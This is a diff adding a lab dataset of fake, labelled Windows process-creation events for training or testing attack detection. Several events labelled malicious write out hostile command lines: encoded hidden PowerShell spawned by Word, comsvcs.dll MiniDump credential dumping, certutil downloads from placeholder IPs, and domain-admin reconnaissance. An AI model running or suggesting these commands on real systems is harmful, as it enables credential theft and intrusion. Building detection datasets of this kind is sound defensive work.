@@ -1,0 +1,269 @@
+{
+ "_note": "FAKE labelled process-creation events for the lab. Command lines are harmless strings.",
+ "events": [
+  {
+   "id": "EV-001",
+   "timestamp": "2026-11-12T10:00:00Z",
+   "host": "WS-FIN-07",
+   "user": "priya.n",
+   "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parent_process": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+   "command_line": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+   "label": "malicious",
+   "technique": "T1059.001"
+  },
+  {
+   "id": "EV-002",
+   "timestamp": "2026-11-12T10:01:00Z",
+   "host": "WS-FIN-09",
+   "user": "rahul.k",
+   "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parent_process": "C:\\Windows\\explorer.exe",
+   "command_line": "powershell.exe -EncodedCommand JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAA=",
+   "label": "malicious",
+   "technique": "T1059.001"
+  },
+  {
+   "id": "EV-003",
+   "timestamp": "2026-11-12T10:02:00Z",
+   "host": "SRV-APP-02",
+   "user": "svc-report",
+   "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parent_process": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+   "command_line": "powershell.exe -NoP -EnC JABzAD0AJwBsAGEAYgAnAA==",
+   "label": "malicious",
+   "technique": "T1059.001"
+  },
+  {
+   "id": "EV-004",
+   "timestamp": "2026-11-12T10:03:00Z",
+   "host": "WS-FIN-07",
+   "user": "priya.n",
+   "process": "C:\\Windows\\System32\\rundll32.exe",
+   "parent_process": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Users\\Public\\l.dmp full",
+   "label": "malicious",
+   "technique": "T1003.001"
+  },
+  {
+   "id": "EV-005",
+   "timestamp": "2026-11-12T10:04:00Z",
+   "host": "SRV-DB-01",
+   "user": "adm-anil",
+   "process": "C:\\Windows\\System32\\rundll32.exe",
+   "parent_process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "command_line": "rundll32.exe comsvcs.dll #24 712 C:\\Windows\\Temp\\m.dmp full",
+   "label": "malicious",
+   "technique": "T1003.001"
+  },
+  {
+   "id": "EV-006",
+   "timestamp": "2026-11-12T10:05:00Z",
+   "host": "WS-FIN-07",
+   "user": "priya.n",
+   "process": "C:\\Windows\\System32\\certutil.exe",
+   "parent_process": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "certutil.exe -urlcache -split -f http://203.0.113.45/a.txt C:\\Users\\Public\\a.txt",
+   "label": "malicious",
+   "technique": "T1105"
+  },
+  {
+   "id": "EV-007",
+   "timestamp": "2026-11-12T10:06:00Z",
+   "host": "WS-HR-03",
+   "user": "meena.s",
+   "process": "C:\\Windows\\System32\\certutil.exe",
+   "parent_process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "command_line": "certutil -urlcache -f http://198.51.100.23/kit.bin kit.bin",
+   "label": "malicious",
+   "technique": "T1105"
+  },
+  {
+   "id": "EV-008",
+   "timestamp": "2026-11-12T10:07:00Z",
+   "host": "WS-FIN-07",
+   "user": "priya.n",
+   "process": "C:\\Windows\\System32\\cmd.exe",
+   "parent_process": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+   "command_line": "cmd.exe /c whoami /all",
+   "label": "malicious",
+   "technique": "T1204.002"
+  },
+  {
+   "id": "EV-009",
+   "timestamp": "2026-11-12T10:08:00Z",
+   "host": "WS-HR-03",
+   "user": "meena.s",
+   "process": "C:\\Windows\\System32\\cmd.exe",
+   "parent_process": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+   "command_line": "cmd.exe /c net group \"domain admins\" /domain",
+   "label": "malicious",
+   "technique": "T1204.002"
+  },
+  {
+   "id": "EV-010",
+   "timestamp": "2026-11-12T10:09:00Z",
+   "host": "WS-IT-01",
+   "user": "adm-anil",
+   "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parent_process": "C:\\Windows\\explorer.exe",
+   "command_line": "powershell.exe -File C:\\scripts\\daily_backup_check.ps1",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-011",
+   "timestamp": "2026-11-12T10:10:00Z",
+   "host": "WS-IT-01",
+   "user": "adm-anil",
+   "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parent_process": "C:\\Windows\\explorer.exe",
+   "command_line": "powershell.exe Get-Service | Where-Object Status -eq Stopped",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-012",
+   "timestamp": "2026-11-12T10:11:00Z",
+   "host": "SRV-APP-02",
+   "user": "svc-monitor",
+   "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parent_process": "C:\\Windows\\System32\\svchost.exe",
+   "command_line": "powershell.exe -NoProfile -File C:\\monitor\\health.ps1",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-013",
+   "timestamp": "2026-11-12T10:12:00Z",
+   "host": "WS-FIN-09",
+   "user": "rahul.k",
+   "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parent_process": "C:\\Windows\\explorer.exe",
+   "command_line": "powershell.exe",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-014",
+   "timestamp": "2026-11-12T10:13:00Z",
+   "host": "WS-FIN-11",
+   "user": "kavya.r",
+   "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parent_process": "C:\\Windows\\CCM\\CcmExec.exe",
+   "command_line": "powershell.exe -NonInteractive -enc SQBuAHMAdABhAGwAbAAtAEEAcABwAA==",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-015",
+   "timestamp": "2026-11-12T10:14:00Z",
+   "host": "WS-FIN-12",
+   "user": "arjun.m",
+   "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parent_process": "C:\\Windows\\CCM\\CcmExec.exe",
+   "command_line": "powershell.exe -EncodedCommand UwB0AGEAcgB0AC0AUwBjAGEAbgA=",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-016",
+   "timestamp": "2026-11-12T10:15:00Z",
+   "host": "SRV-DB-01",
+   "user": "adm-anil",
+   "process": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parent_process": "C:\\Windows\\explorer.exe",
+   "command_line": "powershell.exe Test-NetConnection srv-db-02 -Port 1521",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-017",
+   "timestamp": "2026-11-12T10:16:00Z",
+   "host": "WS-FIN-07",
+   "user": "priya.n",
+   "process": "C:\\Windows\\System32\\rundll32.exe",
+   "parent_process": "C:\\Windows\\explorer.exe",
+   "command_line": "rundll32.exe shell32.dll,Control_RunDLL desk.cpl",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-018",
+   "timestamp": "2026-11-12T10:17:00Z",
+   "host": "WS-HR-03",
+   "user": "meena.s",
+   "process": "C:\\Windows\\System32\\rundll32.exe",
+   "parent_process": "C:\\Windows\\System32\\svchost.exe",
+   "command_line": "rundll32.exe C:\\Windows\\System32\\printui.dll,PrintUIEntry /il",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-019",
+   "timestamp": "2026-11-12T10:18:00Z",
+   "host": "WS-IT-01",
+   "user": "adm-anil",
+   "process": "C:\\Windows\\System32\\certutil.exe",
+   "parent_process": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "certutil -hashfile C:\\tools\\agent.msi SHA256",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-020",
+   "timestamp": "2026-11-12T10:19:00Z",
+   "host": "WS-IT-01",
+   "user": "adm-anil",
+   "process": "C:\\Windows\\System32\\certutil.exe",
+   "parent_process": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "certutil -verify -urlfetch C:\\certs\\corp-root.cer",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-021",
+   "timestamp": "2026-11-12T10:20:00Z",
+   "host": "WS-FIN-09",
+   "user": "rahul.k",
+   "process": "C:\\Windows\\System32\\cmd.exe",
+   "parent_process": "C:\\Windows\\explorer.exe",
+   "command_line": "cmd.exe",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-022",
+   "timestamp": "2026-11-12T10:21:00Z",
+   "host": "WS-FIN-11",
+   "user": "kavya.r",
+   "process": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+   "parent_process": "C:\\Windows\\explorer.exe",
+   "command_line": "EXCEL.EXE C:\\Users\\kavya.r\\Documents\\q3.xlsx",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-023",
+   "timestamp": "2026-11-12T10:22:00Z",
+   "host": "WS-FIN-12",
+   "user": "arjun.m",
+   "process": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+   "parent_process": "C:\\Windows\\explorer.exe",
+   "command_line": "WINWORD.EXE C:\\Users\\arjun.m\\Documents\\policy.docx",
+   "label": "benign",
+   "technique": null
+  },
+  {
+   "id": "EV-024",
+   "timestamp": "2026-11-12T10:23:00Z",
+   "host": "SRV-APP-02",
+   "user": "svc-report",
+   "process": "C:\\Windows\\System32\\cmd.exe",
+   "parent_process": "C:\\Windows\\System32\\svchost.exe",
+   "command_line": "cmd.exe /c C:\\jobs\\rotate_logs.bat",
+   "label": "benign",
+   "technique": null
+  }
+ ]
+}
